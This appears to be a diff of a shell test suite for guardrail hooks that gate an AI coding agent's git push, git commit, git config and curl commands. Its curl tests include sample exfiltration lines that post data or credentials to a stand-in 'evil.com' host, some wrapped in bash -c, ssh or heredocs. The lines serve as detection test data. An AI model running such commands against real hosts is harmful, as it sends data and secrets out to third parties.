+dgpr "FX-1 pass: ; の後の cd は確定" pass "echo a; cd $PR_PROT && git push --all" "$PR_OPEN"
+
+# --- FX-2: 保護リストで通す前に、候補の repo ごとに push を当て直す。remote.*.push の設定があれば通さない ---
+FX_PF="$(pr_repo fx-pf feature git@github.com:acme/prot.git)"
+FX_PM="$(pr_repo fx-pm main git@github.com:acme/prot.git)"
+dgpr "FX-2 ask: 候補の 1 つ（PM）で HEAD が main（どちらも保護）" ask "(cd $FX_PM); git push origin HEAD" "$FX_PF"
+dgpr "FX-2 pass: 候補がどちらも feature なら通す（上の ask と対）" pass "(cd $FX_PF); git push origin HEAD" "$PR_PROT"
+FX_MATCH="$(pr_repo fx-match feature git@github.com:acme/prot.git)"
+git -C "$FX_MATCH" config push.default matching
+git -C "$FX_MATCH" config remote.origin.push '+refs/heads/*:refs/heads/*'
+dgpr "FX-2 ask: 強制の remote.origin.push（と matching）がある保護の repo の git push" ask 'git push' "$FX_MATCH"
+FX_RPUSH="$(pr_repo fx-rpush feature git@github.com:acme/prot.git)"
+git -C "$FX_RPUSH" config remote.origin.push 'refs/heads/feature:refs/heads/feature'
+dgpr "FX-2 ask: remote.origin.push がある保護の repo の --all" ask 'git push --all' "$FX_RPUSH"
+fx_reason="$(jq -nc --arg w "$FX_MATCH" '{tool_input:{command:"git push origin"},cwd:$w}' | CLAUDE_GUARDRAIL_PROTECTED_REPOS_FILE="$PR_LIST" bash "$CONFIRM_HOOK" 2>/dev/null | jq -r '.hookSpecificOutput.permissionDecisionReason // ""')"
+assert_contains "FX-2 明示したリモートは push.default より先に remote.origin.push を見る（理由で確かめる）" "$fx_reason" "remote.origin.push の設定が押す先を決めます"
+
+# --- FX-9: push の理由文の末尾を種類で出し分ける（Default の文言は GD-16 のゴールデンで固定したまま）---
+fx_r() { jq -nc --arg c "$1" --arg w "$2" '{tool_input:{command:$c},cwd:$w}' | bash "$CONFIRM_HOOK" 2>/dev/null | jq -r '.hookSpecificOutput.permissionDecisionReason // ""'; }
+assert_contains "FX-9 Unsure の理由に保護リストの案内" "$(fx_r 'git push --all' "$PR_OPEN")" "protected-push-repos.txt"
+assert_not_contains "FX-9 Hard（--mirror）の理由に既定のブランチの文言を付けない" "$(fx_r 'git push --mirror' "$PR_OPEN")" "既定のブランチへの push は"
+assert_contains "FX-9 Hard（--mirror）の理由は強制・全 ref の確認" "$(fx_r 'git push --mirror' "$PR_OPEN")" "強制・全 ref"
+assert_contains "FX-9 Default の理由は今の文言" "$(fx_r 'git push origin main' "$PR_OPEN")" "既定のブランチへの push は事前にユーザー確認が必要です"
+
+# --- EXD: git の実行先の解決（push と commit で同じ表を当てる。commit は TC 節で同じ配列を回す）---
+# A は保護でない repo、B は保護の repo。どちらにも sub（同じ名前・別の repo）を置き、取り違えると結果が変わるようにする。
+# 行は「テンプレート#実行先#codex」（テンプレートが | を含むので # で区切る）。期待: A=A の repo で走る / B=B の repo で走る / unknown=確定できない / both=A と B のどちらもありうる（サブシェル・パイプは
+# 範囲を読まずに安全側に倒す。(cd B && git X) も both）
+EXD_A="$(pr_repo exd-a feature git@github.com:acme/open.git)"
+EXD_B="$(pr_repo exd-b feature git@github.com:acme/prot.git)"
+pr_repo exd-a/sub feature git@github.com:acme/open.git >/dev/null
+pr_repo exd-b/sub feature git@github.com:acme/prot.git >/dev/null
+EXD_ROWS=(
+    'git @X@#A#'
+    'git -C @B@ @X@#B#'
+    'cd @B@ && git @X@#B#'
+    'cd @B@ && git -C sub @X@#B#'
+    'W=@B@; git -C $W @X@#B#'
+    'W=@A@; W=@B@; git -C $W @X@#unknown#'
+    'git -C $Z @X@#unknown#'
+    'cd - && git @X@#unknown#'
+    '(cd @B@ && git @X@)#both#'
+    '(cd @B@); git @X@#both#'
+    'cd @B@ | git @X@#both#'
+    'git @X@#unknown#codex'
+    'git -C @B@ @X@#B#codex'
+)
+exd_cmd() {  # $1=行のテンプレート, $2=@X@ の置換 → コマンド
+    local t="${1//@A@/$EXD_A}"
+    t="${t//@B@/$EXD_B}"
+    printf '%s' "${t//@X@/$2}"
+}
+for row in "${EXD_ROWS[@]}"; do
+    IFS='#' read -r tpl where mode <<<"$row"
+    want=ask
+    [[ "$where" == B ]] && want=pass
+    [[ "$want" == ask && "$mode" == codex ]] && want=deny
+    dgpr "EXD push（実行先 $where${mode:+、$mode}）: $tpl" "$want" "$(exd_cmd "$tpl" 'push --all')" "$EXD_A" "$mode"
+done
+
+# --- TC: tmp/ の commit を、commit の時点の staged（パス指定ならそのパス）で止める（hook-block-tmp-commit.sh）---
+# wrapper の add の ask を置き換えた。実行先は push と同じ規則で解決し、確定できない commit は見ない（止めない）。
+# 中身を読めない add と commit の同居は deny（同じ呼び出しで add した後の staged は、実行前の hook から見えない）
+tc_run() {  # $1=command, $2=cwd, $3=codex なら turn_id → deny / pass / ask
+    local inp out
+    inp="$(jq -nc --arg c "$1" --arg w "$2" '{tool_name:"Bash",tool_input:{command:$c},cwd:$w}')"
+    if [[ "${3:-}" == codex ]]; then inp="$(jq -c '. + {turn_id:"t-test"}' <<<"$inp")"; fi
+    out="$(printf '%s' "$inp" | bash "$TMP_HOOK" 2>/dev/null)"
+    if [[ -z "$out" ]]; then echo pass; else decision_of "$out"; fi
+}
+tc() {  # $1=ラベル, $2=期待, $3=command, $4=cwd, $5=codex（省略可）
+    assert_equal "TC $1" "$2" "$(tc_run "$3" "$4" "${5:-}")"
+}
+tc_stage() {  # $1=repo, $2=パス。tmp/ は .gitignore の対象でありうるので -f で stage する
+    git -C "$1" add -f -- "$2"
+}
+tc_repo() {  # $1=名前 → staged の無い repo（tmp/x.md・src/a.ts・v2/tmp/y.md は作業ツリーにだけある）
+    local d="$WORK/tc/$1"
+    git_init "$d"
+    mkdir -p "$d/tmp" "$d/src" "$d/v2/tmp"
+    printf 'x\n' >"$d/tmp/x.md"; printf 'a\n' >"$d/src/a.ts"; printf 'y\n' >"$d/v2/tmp/y.md"
+    tc_stage "$d" src/a.ts && git -C "$d" commit -q -m init
+    printf 'b\n' >>"$d/src/a.ts"
+    echo "$d"
+}
+TC_TMP="$(tc_repo staged-tmp)"; tc_stage "$TC_TMP" tmp/x.md
+TC_CLEAN="$(tc_repo clean)"; tc_stage "$TC_CLEAN" src/a.ts
+TC_SUB="$(tc_repo staged-sub)"; tc_stage "$TC_SUB" v2/tmp/y.md
+TC_JA="$(tc_repo staged-ja)"; printf 'j\n' >"$TC_JA/tmp/日本語.md"; tc_stage "$TC_JA" "tmp/日本語.md"
+TC_NL="$(tc_repo staged-nl)"; printf 'n\n' >"$TC_NL/tmp/a"$'\n'"b.md"; tc_stage "$TC_NL" "tmp/a"$'\n'"b.md"
+TC_EMPTY="$(tc_repo empty)"
+# 前提: fixture が狙いどおり（staged の tmp/ がある・無い）でないと、下の pass・deny は何も検査しない
+assert_equal "TC 前提: TC_TMP の staged に tmp/x.md" "tmp/x.md" "$(git -C "$TC_TMP" diff --cached --name-only | grep '^tmp/')"
+assert_equal "TC 前提: TC_CLEAN の staged は src/a.ts だけ" "src/a.ts" "$(git -C "$TC_CLEAN" diff --cached --name-only)"
+assert_equal "TC 前提: TC_NL の staged は引用されて tmp/ で始まらない（-z で読む理由）" "no" \
+    "$(git -C "$TC_NL" diff --cached --name-only | grep -q '^tmp/' && echo yes || echo no)"
+tc "deny: staged に tmp/ がある repo の commit" deny 'git commit -m x' "$TC_TMP"
+tc "deny: -C で指した repo（cwd はきれい）" deny "git -C $TC_TMP commit -m x" "$TC_CLEAN"
+tc "deny: 1 回の代入の -C" deny "W=$TC_TMP; git -C \$W commit -m x" "$TC_CLEAN"
+tc "deny: cd の後の commit" deny "cd $TC_TMP && git commit -m x" "$TC_CLEAN"
+tc "deny: サブディレクトリ v2 から commit（staged に v2/tmp/y.md）" deny 'git commit -m x' "$TC_SUB/v2"
+tc "deny: 日本語のファイル名の tmp/" deny 'git commit -m x' "$TC_JA"
+tc "deny: 改行を含むファイル名の tmp/" deny 'git commit -m x' "$TC_NL"
+tc "deny: パス指定の tmp/" deny 'git commit -m x -- tmp/x.md' "$TC_CLEAN"
+tc "deny: Codex でも -C の絶対パスなら deny" deny "git -C $TC_TMP commit -m x" "$TC_CLEAN" codex
+tc "deny: 同居（index が空からの xargs の add と commit）" deny 'git diff --name-only | xargs git add && git commit -m x' "$TC_EMPTY"
+tc "deny: 同居（変数の引数の add と commit）" deny 'git add $FILES && git commit -m x' "$TC_EMPTY"
+tc "deny: 同居（bash -c の add と commit）" deny "bash -c 'git add src' && git commit -m x" "$TC_EMPTY"
+tc "deny: 同居（eval の add と commit）" deny "eval 'git add src'; git commit -m x" "$TC_EMPTY"
+tc "pass: staged が src/a.ts だけ" pass 'git commit -m x' "$TC_CLEAN"
+tc "pass: commit を含まない xargs の add" pass 'xargs git add < list' "$TC_TMP"
+tc "pass: 展開できない -C（cwd の staged に tmp/ があっても止めない）" pass 'git -C $X commit -m x' "$TC_TMP"
+tc "pass: メッセージに tmp/ を含むだけ" pass 'git commit -m "tmp/ を外す"' "$TC_CLEAN"
+tc "pass: 非 git ディレクトリ" pass 'git commit -m x' "$t_dir"
+tc "pass: パス指定に tmp/ を含まない（staged の tmp/ は commit されない）" pass 'git commit -m x -- src/a.ts' "$TC_TMP"
+tc "pass: 別の repo の commit（cwd の staged の tmp/ は見ない）" pass "git -C $TC_CLEAN commit -m x" "$TC_TMP"
+tc "pass: 直接の引数の add と commit（読める add）" pass 'git add src/a.ts && git commit -m x' "$TC_CLEAN"
+tc "deny: Codex で -C が無くても cwd の repo の staged の tmp/ を見る（旧は止めなかった）" deny 'git commit -m x' "$TC_TMP" codex
+# Codex でも cwd の repo を見る（workdir は見えないが、見る repo が増えても通すものは増えない）。-C の絶対パスがあればそちらを見る
+tc "pass: Codex でも、-C の絶対パスの repo がきれいなら cwd の staged の tmp/ は見ない" pass "git -C $TC_CLEAN commit -m x" "$TC_TMP" codex
+# パス指定の commit: --include は staged も commit する。パスは実行先から repo のルート相対に直し、ルート直下と実行先の直下で照合する
+tc "deny: -i のパス指定でも staged の tmp/ を見る" deny 'git commit -i -m x -- src/a.ts' "$TC_TMP"
+tc "deny: --include のパス指定でも staged の tmp/ を見る" deny 'git commit --include -m x src/a.ts' "$TC_TMP"
+tc "deny: -im のまとめ書き" deny 'git commit -im x -- src/a.ts' "$TC_TMP"
+tc "deny: パス指定の絶対パスの tmp/" deny "git commit -m x -- $TC_CLEAN/tmp/x.md" "$TC_CLEAN"
+tc "deny: サブディレクトリから ../tmp/ のパス指定" deny 'git commit -m x -- ../tmp/x.md' "$TC_CLEAN/v2"
+tc "deny: サブディレクトリの直下の tmp/ のパス指定" deny 'git commit -m x -- tmp/y.md' "$TC_CLEAN/v2"
+tc "pass: サブディレクトリから ../src/ のパス指定" pass 'git commit -m x -- ../src/a.ts' "$TC_CLEAN/v2"
+# 前段は git と commit の語だけを見て python に任せる（フルパス・引用・グローバルオプションの git を落とさない）
+tc "deny: /usr/bin/git commit" deny '/usr/bin/git commit -m x' "$TC_TMP"
+tc "deny: 引用した git" deny '"git" commit -m x' "$TC_TMP"
+tc "deny: git -p commit" deny 'git -p commit -m x' "$TC_TMP"
+# cd を確定とみなすのは列の先頭か ; の後だけ（&& の後の cd は実行されず、commit が cwd で走ることがある）
+tc "deny: && の後の cd（実行されなければ cwd の staged の tmp/ を commit する）" deny "false && cd $TC_CLEAN; git commit -m x" "$TC_TMP"
+tc "deny: || の後の cd" deny "true || cd $TC_CLEAN; git commit -m x" "$TC_TMP"
+tc "deny: if の中の cd" deny "if true; then cd $TC_CLEAN; fi; git commit -m x" "$TC_TMP"
+tc "pass: 先頭の cd は確定（cd 先はきれい）" pass "cd $TC_CLEAN && git commit -m x" "$TC_TMP"
+TC_MSG="$(i=0; while [[ $i -lt 300 ]]; do printf 'これは長い日本語のコミットメッセージの行です。'; i=$((i + 1)); done)"
+# 判定に失敗したら deny に倒す（tmp/ の commit 禁止は規則なので、読めないときは書き直してもらう）
+TC_FAKE="$WORK/tc-fake-python"
+mkdir -p "$TC_FAKE"
+printf '#!/bin/sh\nexit 1\n' >"$TC_FAKE/python3"
+chmod +x "$TC_FAKE/python3"
+out="$(jq -nc --arg w "$TC_CLEAN" '{tool_input:{command:"git commit -m x"},cwd:$w}' | env -u CLAUDE_CODE_HOOK_TRACE PATH="$TC_FAKE:$PATH" bash "$TMP_HOOK" 2>/dev/null)"
+assert_equal "TC python3 が落ちたら、staged がきれいでも deny" "deny" "$(decision_of "$out")"
+tc "deny: 解析できない（閉じていない引用）git commit" deny 'git commit -m "x' "$TC_CLEAN"
+tc "pass: 8 KB 超の日本語の commit メッセージ（heredoc）" pass "$(printf "git commit -F - <<'EOF'\n%s\nEOF" "$TC_MSG")" "$TC_CLEAN"
+# EXD の表を commit に当てる。B（とその sub）の staged に tmp/ を置き、A はきれい
+for d in "$EXD_B" "$EXD_B/sub"; do mkdir -p "$d/tmp"; printf 'x\n' >"$d/tmp/x.md"; tc_stage "$d" tmp/x.md; done
+for row in "${EXD_ROWS[@]}"; do
+    IFS='#' read -r tpl where mode <<<"$row"
+    want=pass
+    [[ "$where" == B || "$where" == both ]] && want=deny
+    tc "EXD commit（実行先 $where${mode:+、$mode}）: $tpl" "$want" "$(exd_cmd "$tpl" 'commit -m x')" "$EXD_A" "$mode"
+done
+
+# --- GC: permissions.ask を空にし、git config の --global・--system の書き込みだけを hook で ask にする ---
+# 全 repo に効く書き込みだけを確認する。読み取り・repo の設定・戻せる git 操作（checkout・rebase・reset・rm）は通す。
+# 旧形式は位置引数の数で読み書きを決める（キーだけは読み取り）。値の get・list を読み取りの印と取り違えない
+assert_equal "GC permissions.ask が空" "true" "$(jq '.permissions.ask == []' "$REPO_ROOT/claude/settings.json")"
+gc() { t_expect "GC $1" "$2" "$3" "$CONFIRM_HOOK"; }
+for cmd in 'git config --global user.email a@b' 'git config --system core.editor vim' 'git config --global --unset x' \
+    'git config --global --unset-all x' 'git config --global --add x y' 'git config --global --replace-all x y' \
+    'git config --global --edit' 'git config --global -e' 'git config --global --rename-section a b' \
+    'git config --global --remove-section a' 'git config set --global x y' 'git config unset --global x' \
+    'git -C /r config --global x y' 'echo hi && git config --global core.hooksPath /x' \
+    'git config --global core.editor list' 'git config --global alias.x get' "bash -c 'git config --global x y'" \
+    'git config --global --get x; git config --global y z' 'env A=1 git config --global x y' \
+    'git config --global x "unterminated'; do
+    gc "ask: $cmd" ask "$cmd"
+done
+for cmd in 'git checkout -- f' 'git checkout feat' 'git rebase origin/main' 'git reset --keep HEAD~1' 'git reset HEAD f' \
+    'git rm f' 'git config user.email a@b' 'git config --local x y' 'git config --global user.email' \
+    'git config --global --get user.email' 'git config --global --get-all x' 'git config --global --get-regexp x' \
+    'git config --global --list' 'git config --global -l' 'git config get --global user.email' 'git config list --global' \
+    'git config --global --show-origin --get x' 'git config core.quotepath off' 'git commit -m "git config --global を直す"' \
+    "$(printf "cat <<'EOF' > a.md\ngit config --global x y\nEOF")" 'git -c core.quotepath=off status' \
+    'git -c core.quotepath=off config --get x' 'git config --get x && git -c a=b status' \
+    'cat ~/.config/a "unterminated' 'git config --get x "unterminated'; do
+    gc "pass: $cmd" pass "$cmd"
+done
+assert_ask_becomes_deny "GC-CX git config --global の書き込み" "$CONFIRM_HOOK" \
+    "$(claude_payload '{"tool_name":"Bash","tool_input":{"command":"git config --global x y"},"cwd":"/"}')" "git config"
+
 # --- LG: SKILL.md の lint の判定（Claude 側。Write / Edit / MultiEdit）---
 LG_DIR="$WORK/lg/skills/demo"
 mkdir -p "$LG_DIR"
@@ -2549,6 +2893,8 @@ ec_run() {  # $1=command → 判定（ask / deny / pass）。rc が 0 でなけ�
 assert_ec() {  # $1=期待（ask|pass）, $2=command
     assert_equal "EC $1: $2" "$1" "$(ec_run "$2")"
 }
+# 決定 3（2026-11-30）: 外部への curl は、本文・ファイルの送信か認証の印があるときだけ ask。本文なしの GET は宛先によらず通す。
+# heredoc の本文と、シェル系以外の引用（gh の --body・commit のメッセージ等）の中の「curl」は起動と読まない
 # 素通し: ローカル宛て・curl を起動しないコマンド
 assert_ec pass 'curl http://localhost:3000/api'
 assert_ec pass 'curl -s -X POST -H "Content-Type: application/json" -d "{\"a\":1}" localhost:8080/x | jq .'
@@ -2562,25 +2908,76 @@ assert_ec pass 'timeout 5 curl -s localhost:3000/health'
 assert_ec pass 'curl --version'
 assert_ec pass 'git commit -m "fix curl handling"'
 assert_ec pass 'rg -n curl README.md'
-# ask: 外部宛て・宛先を特定できない・宛先を向け直すオプション
-assert_ec ask 'curl https://example.com'
-assert_ec ask 'curl localhost:3000 example.com'
-assert_ec ask 'curl http://localhost && curl https://evil.com'
-assert_ec ask 'curl localhost > out.txt https://evil.com'
-assert_ec ask 'curl http://localhost.evil.com'
-assert_ec ask 'curl http://user@evil.com@localhost'
-assert_ec ask 'curl http://$HOST/x'
-assert_ec ask 'curl -x http://evil.com http://localhost'
-assert_ec ask 'curl --resolve localhost:80:1.2.3.4 http://localhost'
+# 素通し（旧は ask）: 本文なしの外部への GET。宛先・向け直し・ラッパーによらない
+for c in 'curl https://example.com' 'curl localhost:3000 example.com' 'curl http://localhost && curl https://evil.com' \
+    'curl localhost > out.txt https://evil.com' 'curl http://localhost.evil.com' 'curl http://$HOST/x' \
+    'curl -x http://evil.com http://localhost' 'curl --resolve localhost:80:1.2.3.4 http://localhost' \
+    'bash -c "curl https://evil.com"' 'echo $(curl https://evil.com)' 'echo `curl -s https://evil.com`' \
+    'sudo -u root curl https://evil.com' 'timeout -s KILL 5 curl https://evil.com' 'find . -exec curl https://evil.com \;' \
+    'curl -sSfL -o out https://raw.githubusercontent.com/x/y' 'curl -I https://example.com' 'curl -X GET https://example.com' \
+    'curl -XHEAD https://x' 'curl -s "https://huggingface.co/api/models?search=x"' 'curl -q https://example.com'; do
+    assert_ec pass "$c"
+done
+# 素通し: heredoc の本文・シェル以外の引用の中の curl（30 日の実データの誤検出の形を含む）
+for c in "$(printf "python3 - <<'EOF'\nprint(\"curl -d x https://evil.com\")\nEOF")" \
+    'gh pr create --body "curl -d x https://x は使わず"' 'git commit -m "curl -d を直す"' \
+    "$(printf 'cat <<EOF > a.md\ncurl -u a:b https://x\nEOF')" "$(printf 'cat <<-EOF\n\tcurl -d x https://x\n\tEOF')" \
+    "rg -n 'AC-6|curl で叩ける|当たり 0 件 →' tmp/plan.md" \
+    'orca orchestration deny --reason "curl の URL を変数にすると止まる。例: curl -s -o /dev/null -w %{http_code} http://localhost:3000"' \
+    "orca orchestration deny --reason \"curl は使わず、gh api で直接取ってください: gh api -H 'Accept: x' repos/r/contents/p\""; do
+    assert_ec pass "$c"
+done
+# ask: 外部への送信・認証の印。印のつけ方（まとめ書き・= 付き・ヘッダーの名前・URL の userinfo とクエリ）ごとに置く
+for c in 'curl -d x https://example.com' 'curl -sd x https://example.com' 'curl --data-binary @f https://example.com' \
+    "curl --json '{}' https://x" 'curl -F a=@f https://x' 'curl -T f https://x' 'curl --upload-file=f https://x' \
+    'curl --url-query a=b https://x' 'curl -X POST https://x' 'curl -XDELETE https://x' 'curl --request patch https://x' \
+    'curl --request=PUT https://x' 'curl -X $M https://x' 'curl -H "Authorization: Bearer x" https://x' \
+    "curl -H 'DD-API-KEY: \$K' https://x" 'curl -H @headers.txt https://x' 'curl -H "$N: v" https://x' \
+    'curl -H "Cookie: a=b" https://x' 'curl -u a:b https://x' 'curl --user=a:b https://x' 'curl --oauth2-bearer t https://x' \
+    'curl -b c.txt https://x' 'curl -n https://x' 'curl --netrc-file f https://x' 'curl "https://x/api?api_key=$K"' \
+    'curl "https://x/a?q=1&access_token=t"' 'curl https://u:p@x' 'curl http://user@evil.com@localhost' \
+    'curl -x http://u:p@proxy https://x' 'bash -c "curl -d x https://evil.com"' "nohup sh -c 'curl -d x https://evil.com'" \
+    "timeout 5 bash -c 'curl -u a:b https://x'" "xargs sh -c 'curl https://x'" 'echo $(curl -d x https://evil.com)' \
+    'curl -d x http://$HOST/x' 'curl -d x -x http://evil.com http://localhost' 'curl -L -d x http://localhost:3000/r' \
+    'curl --location-trusted -u a:b http://localhost/r' "ssh host 'curl -d x https://evil.com'" \
+    "$(printf "bash <<'EOF'\ncurl -d x https://evil.com\nEOF")" "$(printf 'sh -s <<EOF\ncurl -u a:b https://x\nEOF')" \
+    'watch "curl -d x https://evil.com"' 'watch -n 1 curl -d x https://evil.com' 'ssh host curl -u a:b https://x'; do
+    assert_ec ask "$c"
+done
+# ask: --expand- 付きのオプションは、展開の値で宛先・クエリ・本文・ヘッダーが決まり、hook からは読めない
+for c in 'curl --expand-data "{{x}}" https://example.com' 'curl --expand-header "Authorization: {{t}}" https://x' \
+    'curl --expand-url "https://example.com/{{p}}"' 'curl --variable x=1 --expand-url "https://x/{{x}}"'; do
+    assert_ec ask "$c"
+done
+assert_ec pass 'curl --variable x=1 https://example.com'
+# 秘密の名前は語の境界で照合する（camelCase・_・- で分ける。部分一致にしない）
+for c in 'curl "https://x/a?session_id=1"' 'curl "https://x/a?accessToken=t"' 'curl -H "X-Session-Id: s" https://x' \
+    'curl -H "clientSecret: s" https://x' 'curl --proxy-cert c https://x' 'curl --proxy-key k https://x' \
+    'curl --proxy-pass p https://x' 'curl "https://x/a?access_token=t"' 'curl -H "X-Api-Key: k" https://x' \
+    'curl -H "DD-API-KEY: k" https://x'; do
+    assert_ec ask "$c"
+done
+for c in 'curl "https://x/a?keyword=abc"' 'curl "https://x/a?design=abc"' 'curl -H "X-Author: me" https://x' \
+    'curl -H "Accept: x" https://x'; do
+    assert_ec pass "$c"
+done
+# ask: 読めないもの（設定ファイル・標準入力からの引数・解析の失敗）
 assert_ec ask 'curl -K conf http://localhost'
-assert_ec ask 'bash -c "curl https://evil.com"'
-assert_ec ask 'echo $(curl https://evil.com)'
-assert_ec ask 'echo `curl -s https://evil.com`'
-assert_ec ask 'sudo -u root curl https://evil.com'
-assert_ec ask 'timeout -s KILL 5 curl https://evil.com'
+assert_ec ask 'curl --config=conf https://x'
 assert_ec ask 'xargs -n 1 curl < urls.txt'
-assert_ec ask 'find . -exec curl https://evil.com \;'
 assert_ec ask 'curl "unterminated'
+# 既定の設定ファイル（~/.curlrc 等）は送信・認証を足しうる。あれば、-q の無い外部への curl は今どおり ask。
+# 場所はテストの冒頭で存在しないパスに固定してある（CLAUDE_GUARDRAIL_CURLRC_PATHS）。ここだけ実在のファイルを渡す
+EC_RC="$WORK/ec-curlrc"
+printf 'user = a:b\n' >"$EC_RC"
+ec_rc() {  # $1=期待, $2=command
+    local out
+    out="$(jq -nc --arg c "$2" '{tool_name:"Bash",tool_input:{command:$c}}' | CLAUDE_GUARDRAIL_CURLRC_PATHS="$WORK/none:$EC_RC" bash "$CURL_HOOK" 2>/dev/null)"
+    assert_equal "EC 既定の設定ファイルあり $1: $2" "$1" "$([[ -z "$out" ]] && echo pass || decision_of "$out")"
+}
+ec_rc ask 'curl https://example.com'
+ec_rc pass 'curl -q https://example.com'
+ec_rc pass 'curl http://localhost:3000'
 # 判定の python3 が落ちたら ask に倒す（素通しにするとガードが黙って開く）
 EC_FAKE="$WORK/ec-fake-python"
 mkdir -p "$EC_FAKE"
